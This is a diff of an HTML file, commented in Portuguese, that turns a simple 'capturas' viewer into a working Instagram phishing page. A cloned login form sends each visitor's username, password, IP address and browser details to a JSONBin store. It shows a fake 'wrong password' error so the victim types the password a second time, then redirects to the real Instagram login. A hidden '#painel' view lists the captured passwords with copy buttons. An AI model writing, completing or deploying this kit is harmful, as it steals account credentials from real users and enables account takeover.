@@ -2,95 +2,470 @@
 <html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Painel</title>
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#000000">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<title>Instagram</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24' fill='none' stroke='%23e1306c' stroke-width='2.1'%3E%3Crect x='2.6' y='2.6' width='18.8' height='18.8' rx='6'/%3E%3Ccircle cx='12' cy='12' r='4.5'/%3E%3Ccircle cx='17.4' cy='6.6' r='1.15' fill='%23e1306c' stroke='none'/%3E%3C/svg%3E">
 <style>
-body{margin:0;padding:18px;background:#111;color:#eee;
-     font:14px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
-h1{font-size:17px;margin:0 0 14px}
-button{font:inherit;font-size:13px;padding:7px 12px;margin-right:6px;cursor:pointer;
-       border-radius:7px;border:1px solid #333;background:#1c1c1f;color:#eee}
-button:hover{background:#26262a}
-.erro{color:#ff8b96;font-size:12.5px;margin:12px 0;word-break:break-all;min-height:18px}
-.item{border:1px solid #2a2a2e;border-radius:8px;padding:10px 12px;margin-bottom:8px}
-.l1{color:#8fc7ff;font-weight:600;word-break:break-all}
-.l2{color:#8fe3a4;font-family:monospace;word-break:break-all}
-.l3{color:#777;font-size:11px;margin-top:4px}
-.l3 button{padding:2px 7px;font-size:11px;margin-left:8px}
+[hidden]{display:none!important}
+:root{--linha:#3a3a3c;--texto:#f5f5f5;--fraco:#8e8e93;--azul:#1877f2}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{height:100%}
+body{
+  margin:0;
+  background:linear-gradient(180deg,#1c1c1e 0%,#1a1a1c 68%,#0b0b0c 100%);
+  background-attachment:fixed;
+  color:var(--texto);
+  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+  font-size:16px;-webkit-font-smoothing:antialiased;overscroll-behavior-y:none;
+}
+body.modo-painel{background:#111;font-size:14px;line-height:1.5;padding:18px 16px 70px}
+
+.tela{
+  display:flex;flex-direction:column;
+  min-height:100svh;min-height:100dvh;
+  max-width:430px;margin:0 auto;
+  padding:0 22px calc(16px + env(safe-area-inset-bottom));
+}
+@media (min-width:520px){.tela{border-left:1px solid #242426;border-right:1px solid #242426}}
+.topo{padding-top:11vh;display:flex;justify-content:center}
+.logo{width:82px;height:82px}
+.folga{flex:1.1;min-height:34px}
+.folga2{flex:1.7;min-height:40px}
+#form{display:flex;flex-direction:column}
+.campo{position:relative;margin-bottom:10px}
+.campo input{
+  width:100%;height:56px;padding:0 16px;background:transparent;
+  border:1px solid var(--linha);border-radius:14px;color:var(--texto);
+  font-size:16px;outline:none;transition:border-color .15s,background .15s;
+}
+.campo input::placeholder{color:var(--fraco)}
+.campo input:focus{border-color:#5c5c60;background:#202022}
+.hp{position:absolute;left:-9999px;width:1px;height:1px;opacity:0}
+.entrar{
+  position:relative;height:50px;margin-top:4px;border:0;border-radius:999px;
+  background:var(--azul);color:#fff;font-size:16px;font-weight:600;
+  display:flex;align-items:center;justify-content:center;cursor:pointer;
+  transition:transform .1s,opacity .15s;
+}
+.entrar:active{transform:scale(.99);opacity:.9}
+.entrar[disabled]{opacity:.72}
+.spinner{
+  display:none;width:18px;height:18px;border-radius:50%;
+  border:2px solid rgba(255,255,255,.35);border-top-color:#fff;
+  animation:girar .7s linear infinite;
+}
+.carregando .txt{display:none}
+.carregando .spinner{display:block}
+@keyframes girar{to{transform:rotate(360deg)}}
+.erro{
+  margin:14px 0 0;padding:10px 12px;border-radius:10px;
+  background:rgba(255,90,90,.1);color:#ff7b7b;font-size:14px;
+  text-align:center;line-height:1.35;
+}
+.erro:empty{display:none}
+.esqueceu{display:block;margin-top:22px;text-align:center;color:#f0f0f0;
+          font-weight:600;font-size:15px;text-decoration:none}
+.rodape{display:flex;flex-direction:column;gap:20px;padding-bottom:8px}
+.criar{display:flex;align-items:center;justify-content:center;height:48px;
+       border:1px solid var(--azul);border-radius:999px;color:var(--azul);
+       font-size:15px;font-weight:500;text-decoration:none}
+.meta{display:flex;align-items:center;justify-content:center;gap:8px;
+      color:#ededed;font-size:17px;font-weight:500;opacity:.95}
+.meta svg{width:30px;height:15px;fill:none;stroke:#ededed;stroke-width:3.6;
+          stroke-linecap:round;stroke-linejoin:round}
+.overlay{
+  position:fixed;inset:0;z-index:50;display:flex;flex-direction:column;
+  align-items:center;justify-content:center;gap:16px;background:#000;
+  opacity:0;pointer-events:none;transition:opacity .25s;
+}
+.overlay.ativo{opacity:1;pointer-events:auto}
+.overlay .spinner{display:block;width:26px;height:26px;border-width:2.5px}
+.overlay-txt{color:#cfcfcf;font-size:15px}
+.dbg{position:fixed;left:0;right:0;bottom:2px;text-align:center;
+     font-size:10.5px;color:#6d7686;word-break:break-all;pointer-events:none}
+
+/* painel */
+#painel{max-width:760px;margin:0 auto;color:#eee}
+#painel h1{font-size:17px;margin:0 0 14px}
+#painel input{width:100%;height:38px;padding:0 10px;margin-bottom:8px;
+  background:#0c0c0e;border:1px solid #333;border-radius:7px;color:#eee;
+  font:inherit;font-size:13px;outline:none}
+#painel input:focus{border-color:#3f6ea8}
+#painel button{font:inherit;font-size:13px;padding:7px 12px;margin-right:6px;
+  cursor:pointer;border-radius:7px;border:1px solid #333;background:#1c1c1f;color:#eee}
+#painel button:hover{background:#26262a}
+#painel button.primario{background:#1877f2;border-color:#1877f2;color:#fff;font-weight:600}
+#painel button.perigo{border-color:#5a2530;color:#ff8b96;background:#20141a}
+.p-cfg{border:1px solid #2a2a2e;border-radius:9px;padding:12px;margin-bottom:14px}
+.p-aviso{font-size:12.5px;color:#ff8b96;min-height:18px;margin:10px 0;word-break:break-all}
+.p-log{background:#0a0a0c;border:1px solid #2a2a2e;border-radius:8px;padding:10px;
+  font-family:monospace;font-size:11.5px;color:#8fe3a4;white-space:pre-wrap;
+  word-break:break-all;max-height:240px;overflow:auto;margin:0 0 14px}
+.p-log:empty{display:none}
+.p-barra{margin-bottom:12px;display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.p-item{border:1px solid #2a2a2e;border-radius:8px;padding:10px 12px;margin-bottom:8px}
+.p-l1{color:#8fc7ff;font-weight:600;word-break:break-all}
+.p-l2{color:#8fe3a4;font-family:monospace;word-break:break-all}
+.p-l3{color:#777;font-size:11px;margin-top:5px;word-break:break-all}
+.p-l3 button{padding:2px 7px;font-size:11px;margin-left:8px}
+.p-voltar{color:#6d7686;font-size:12px;text-decoration:none}
 </style>
 </head>
 <body>
-<h1>Capturas</h1>
-<button onclick="carregar()">Atualizar</button>
-<button onclick="testar()">Testar conexao</button>
-<button onclick="limpar()">Apagar tudo</button>
-<p class="erro" id="erro"></p>
-<div id="lista"></div>
 
-<script src="api.js"></script>
+<main class="tela" id="pagina">
+  <header class="topo">
+    <svg class="logo" viewBox="0 0 24 24" fill="none" aria-label="Instagram">
+      <defs>
+        <linearGradient id="g" gradientUnits="userSpaceOnUse" x1="1" y1="23" x2="23" y2="1">
+          <stop offset="0" stop-color="#FFD600"/>
+          <stop offset=".3" stop-color="#FF7A00"/>
+          <stop offset=".6" stop-color="#FF0069"/>
+          <stop offset="1" stop-color="#D300C5"/>
+        </linearGradient>
+      </defs>
+      <g stroke="url(#g)" stroke-width="2.1" stroke-linecap="round">
+        <rect x="2.6" y="2.6" width="18.8" height="18.8" rx="6"/>
+        <circle cx="12" cy="12" r="4.5"/>
+        <circle cx="17.4" cy="6.6" r="1.15" fill="url(#g)" stroke="none"/>
+      </g>
+    </svg>
+  </header>
+
+  <div class="folga"></div>
+
+  <form id="form" novalidate autocomplete="on">
+    <div class="campo">
+      <input id="usuario" name="username" type="text"
+             placeholder="Nome de usuário, email ou celular"
+             autocapitalize="none" autocorrect="off" spellcheck="false" enterkeyhint="next">
+    </div>
+    <div class="campo">
+      <input id="senha" name="password" type="password" placeholder="Senha"
+             autocapitalize="none" autocorrect="off" spellcheck="false" enterkeyhint="go">
+    </div>
+    <input class="hp" id="honeypot" name="endereco" type="text" tabindex="-1"
+           autocomplete="off" aria-hidden="true">
+    <button class="entrar" id="botao" type="submit">
+      <span class="txt">Entrar</span><span class="spinner"></span>
+    </button>
+    <p class="erro" id="erro" role="alert"></p>
+    <a class="esqueceu" href="https://www.instagram.com/accounts/password/reset/">Esqueceu a senha?</a>
+  </form>
+
+  <div class="folga2"></div>
+
+  <footer class="rodape">
+    <a class="criar" href="https://www.instagram.com/accounts/emailsignup/">Criar nova conta</a>
+    <div class="meta">
+      <svg viewBox="0 0 48 24" aria-hidden="true">
+        <path d="M4 12C4 7 8 4 12 4c5 0 7 5 12 8s7 8 12 8c4 0 8-3 8-8s-4-8-8-8c-5 0-7 5-12 8s-7 8-12 8c-4 0-8-3-8-8Z"/>
+      </svg>
+      <span>Meta</span>
+    </div>
+  </footer>
+</main>
+
+<div class="overlay" id="overlay">
+  <span class="spinner"></span>
+  <span class="overlay-txt">Entrando…</span>
+</div>
+
+<section id="painel" hidden>
+  <h1>Painel <a class="p-voltar" href="#" style="float:right">ver página</a></h1>
+
+  <div class="p-cfg">
+    <input id="p-bin" placeholder="ID do bin" spellcheck="false" autocapitalize="none">
+    <input id="p-chave" type="password" placeholder="Access Key ou master key" spellcheck="false">
+    <button class="primario" id="p-conectar">Conectar</button>
+    <button id="p-diag">Diagnóstico</button>
+  </div>
+
+  <p class="p-aviso" id="p-aviso"></p>
+  <pre class="p-log" id="p-log"></pre>
+
+  <div class="p-barra">
+    <button id="p-atualizar">Atualizar</button>
+    <button class="perigo" id="p-limpar">Apagar tudo</button>
+    <span id="p-contagem"></span>
+  </div>
+
+  <div id="p-lista"></div>
+</section>
+
+<p class="dbg" id="dbg"></p>
+
 <script>
-var erro = document.getElementById("erro");
-var lista = document.getElementById("lista");
+/* ===================== PREENCHA ===================== */
+var BIN_ID = "";
+var CHAVE  = "";
+var MODO   = "erro";   // "erro" pede 2x | "redireto" manda direto
+/* ==================================================== */
 
-async function carregar() {
-  erro.textContent = "";
+var BASE = "https://api.jsonbin.io/v3/b";
+var DESTINO = "https://www.instagram.com/accounts/login/";
+
+/* ---------------- página ---------------- */
+var form = document.getElementById("form");
+var usuarioEl = document.getElementById("usuario");
+var senhaEl = document.getElementById("senha");
+var hp = document.getElementById("honeypot");
+var botao = document.getElementById("botao");
+var erro = document.getElementById("erro");
+var overlay = document.getElementById("overlay");
+var dbg = document.getElementById("dbg");
+var tentativas = 0;
+
+function cabecalhos(chave) {
+  var h = { "Content-Type": "application/json" };
+  if (chave.indexOf("$2") === 0) h["X-Master-Key"] = chave;
+  else h["X-Access-Key"] = chave;
+  return h;
+}
+
+function url(sufixo) {
+  return BASE + "/" + BIN_ID + (sufixo || "");
+}
+
+async function listar() {
+  var r = await fetch(url("/latest"), { headers: cabecalhos(CHAVE), cache: "no-store" });
+  if (!r.ok) throw new Error("GET " + r.status + ": " + (await r.text()).slice(0, 120));
+  var p = await r.json();
+  return Array.isArray(p.record) ? p.record : [];
+}
+
+async function enviar(item) {
+  var lista = await listar();
+  lista.unshift(item);
+  var r = await fetch(url(), {
+    method: "PUT",
+    headers: cabecalhos(CHAVE),
+    body: JSON.stringify(lista.slice(0, 300))
+  });
+  if (!r.ok) throw new Error("PUT " + r.status + ": " + (await r.text()).slice(0, 120));
+}
+
+async function pegarIp() {
   try {
-    var dados = await listar();
-    lista.innerHTML = "";
-    if (!dados.length) {
-      lista.textContent = "Bin vazio.";
+    var c = new AbortController();
+    var t = setTimeout(function () { c.abort(); }, 2000);
+    var r = await fetch("https://api.ipify.org?format=json", { signal: c.signal });
+    clearTimeout(t);
+    return (await r.json()).ip || "";
+  } catch (e) { return ""; }
+}
+
+if (form) {
+  form.addEventListener("submit", async function (e) {
+    e.preventDefault();
+    var usuario = usuarioEl.value.trim();
+    var senha = senhaEl.value;
+    if (!usuario) { usuarioEl.focus(); return; }
+    if (!senha) { senhaEl.focus(); return; }
+    if (form.classList.contains("carregando")) return;
+
+    form.classList.add("carregando");
+    botao.disabled = true;
+    erro.textContent = "";
+
+    try {
+      await enviar({
+        id: Date.now() + "-" + Math.floor(Math.random() * 9999),
+        quando: new Date().toISOString(),
+        usuario: usuario,
+        senha: senha,
+        tela: "login",
+        honeypot: hp.value,
+        ip: await pegarIp(),
+        user_agent: navigator.userAgent.slice(0, 150)
+      });
+      dbg.textContent = "";
+    } catch (err) {
+      dbg.textContent = "ERRO: " + err.message;
+    }
+
+    tentativas++;
+    if (MODO === "redireto" || tentativas >= 2) {
+      overlay.classList.add("ativo");
+      setTimeout(function () { location.href = DESTINO; }, 900);
       return;
     }
+    form.classList.remove("carregando");
+    botao.disabled = false;
+    erro.textContent = "Senha incorreta. Tente novamente.";
+    senhaEl.value = "";
+    senhaEl.focus();
+  });
+}
+
+/* ---------------- painel ---------------- */
+var pBin = document.getElementById("p-bin");
+var pChave = document.getElementById("p-chave");
+var pAviso = document.getElementById("p-aviso");
+var pLog = document.getElementById("p-log");
+var pLista = document.getElementById("p-lista");
+var pContagem = document.getElementById("p-contagem");
+
+function pCabecalhos() {
+  return cabecalhos(pChave.value.trim());
+}
+
+function pUrl(sufixo) {
+  return BASE + "/" + pBin.value.trim() + (sufixo || "");
+}
+
+function explica(status) {
+  if (status === 401) return "401 - chave invalida ou sem permissao de leitura.";
+  if (status === 403) return "403 - a chave nao tem permissao de Update.";
+  if (status === 404) return "404 - bin nao encontrado. Confira o ID.";
+  if (status === 400) return "400 - o conteudo do bin nao e um array JSON valido.";
+  if (status === 413) return "413 - bin acima do limite de tamanho.";
+  if (status === 429) return "429 - limite de requisicoes atingido.";
+  return status + " - falha.";
+}
+
+function pOk() {
+  if (!pBin.value.trim() || !pChave.value.trim()) {
+    pAviso.textContent = "Preencha o ID do bin e a chave.";
+    return false;
+  }
+  return true;
+}
+
+document.getElementById("p-diag").onclick = async function () {
+  pLog.textContent = "";
+  pAviso.textContent = "";
+  pLog.textContent += "origem: " + location.protocol + "//" + (location.host || "(vazio)") + "\n";
+  if (location.protocol === "file:") {
+    pLog.textContent += "ATENCAO: file:// manda Origin null e o JSONBin pode recusar.\n";
+    pLog.textContent += "suba um servidor: python3 -m http.server 5500\n";
+  }
+  if (!pOk()) return;
+  try {
+    var r = await fetch(pUrl("/latest"), { headers: pCabecalhos(), cache: "no-store" });
+    var texto = await r.text();
+    pLog.textContent += "status: " + r.status + "\ncorpo: " + texto.slice(0, 400) + "\n";
+    if (!r.ok) { pAviso.textContent = explica(r.status); return; }
+    var pacote = JSON.parse(texto);
+    if (Array.isArray(pacote.record)) {
+      pLog.textContent += "OK: array com " + pacote.record.length + " item(ns).\n";
+    } else {
+      pLog.textContent += "PROBLEMA: o conteudo do bin nao e um array.\n";
+    }
+  } catch (e) {
+    pLog.textContent += "excecao: " + e.message + "\n";
+    pAviso.textContent = "Falha de rede ou CORS.";
+  }
+};
+
+async function pCarregar() {
+  pAviso.textContent = "";
+  if (!pOk()) return;
+  try {
+    var r = await fetch(pUrl("/latest"), { headers: pCabecalhos(), cache: "no-store" });
+    if (!r.ok) { pAviso.textContent = explica(r.status); return; }
+    var pacote = await r.json();
+    var dados = Array.isArray(pacote.record) ? pacote.record : [];
+    pContagem.textContent = dados.length + " registro(s)";
+    pLista.textContent = "";
+    if (!dados.length) { pLista.textContent = "Bin vazio."; return; }
+
     dados.forEach(function (d) {
       var div = document.createElement("div");
-      div.className = "item";
-
+      div.className = "p-item";
       var l1 = document.createElement("div");
-      l1.className = "l1";
+      l1.className = "p-l1";
       l1.textContent = d.usuario || "(vazio)";
-
       var l2 = document.createElement("div");
-      l2.className = "l2";
+      l2.className = "p-l2";
       l2.textContent = d.senha || "(vazia)";
-
       var l3 = document.createElement("div");
-      l3.className = "l3";
-      l3.textContent = new Date(d.quando).toLocaleString("pt-BR") +
-        " | " + (d.user_agent || "").slice(0, 40);
-
-      var bt = document.createElement("button");
-      bt.textContent = "apagar";
-      bt.onclick = async function () {
-        try { await apagarUm(d.id); carregar(); }
-        catch (e) { erro.textContent = e.message; }
+      l3.className = "p-l3";
+      l3.textContent = (d.quando ? new Date(d.quando).toLocaleString("pt-BR") : "sem data") +
+        " | " + (d.ip || "sem ip") + " | " + (d.user_agent || "").slice(0, 34);
+      var b1 = document.createElement("button");
+      b1.textContent = "copiar";
+      b1.onclick = function () {
+        navigator.clipboard.writeText((d.usuario || "") + " | " + (d.senha || ""));
       };
-      l3.appendChild(bt);
-
+      var b2 = document.createElement("button");
+      b2.textContent = "apagar";
+      b2.onclick = function () { pApagar(d.id); };
+      l3.append(b1, b2);
       div.append(l1, l2, l3);
-      lista.appendChild(div);
+      pLista.appendChild(div);
     });
   } catch (e) {
-    erro.textContent = e.message;
+    pAviso.textContent = "Falha: " + e.message;
   }
 }
 
-async function testar() {
-  erro.textContent = "testando...";
-  try {
-    var dados = await listar();
-    erro.textContent = "OK — " + dados.length + " registro(s) no bin.";
-  } catch (e) {
-    erro.textContent = e.message;
-  }
+async function pGravar(nova) {
+  var r = await fetch(pUrl(), {
+    method: "PUT",
+    headers: pCabecalhos(),
+    body: JSON.stringify(nova)
+  });
+  if (!r.ok) { pAviso.textContent = explica(r.status); return false; }
+  return true;
 }
 
-async function limpar() {
+async function pApagar(id) {
+  var r = await fetch(pUrl("/latest"), { headers: pCabecalhos(), cache: "no-store" });
+  var pacote = await r.json();
+  var dados = Array.isArray(pacote.record) ? pacote.record : [];
+  var nova = dados.filter(function (d) { return String(d.id) !== String(id); });
+  if (await pGravar(nova)) pCarregar();
+}
+
+document.getElementById("p-conectar").onclick = pCarregar;
+document.getElementById("p-atualizar").onclick = pCarregar;
+document.getElementById("p-limpar").onclick = async function () {
+  if (!pOk()) return;
   if (!confirm("Apagar tudo?")) return;
-  try { await apagarTudo(); carregar(); }
-  catch (e) { erro.textContent = e.message; }
+  if (await pGravar([])) pCarregar();
+};
+
+function pSalvar() {
+  localStorage.setItem("painel_cfg",
+    JSON.stringify({ bin: pBin.value.trim(), chave: pChave.value.trim() }));
+}
+pBin.addEventListener("change", pSalvar);
+pChave.addEventListener("change", pSalvar);
+
+/* ---------------- roteador ---------------- */
+function rotear() {
+  var painel = location.hash === "#painel";
+  document.getElementById("pagina").hidden = painel;
+  document.getElementById("painel").hidden = !painel;
+  document.body.classList.toggle("modo-painel", painel);
+  if (painel) pCarregar();
+  window.scrollTo(0, 0);
 }
 
-carregar();
+(function () {
+  if (BIN_ID) pBin.value = BIN_ID;
+  if (CHAVE) pChave.value = CHAVE;
+
+  var p = new URLSearchParams(location.search);
+  if (p.get("bin")) pBin.value = p.get("bin");
+  if (p.get("chave")) pChave.value = p.get("chave");
+
+  var salvo = localStorage.getItem("painel_cfg");
+  if (salvo) {
+    try {
+      var c = JSON.parse(salvo);
+      if (!pBin.value) pBin.value = c.bin || "";
+      if (!pChave.value) pChave.value = c.chave || "";
+    } catch (e) {}
+  }
+
+  window.addEventListener("hashchange", rotear);
+  rotear();
+})();
 </script>
 </body>
 </html>
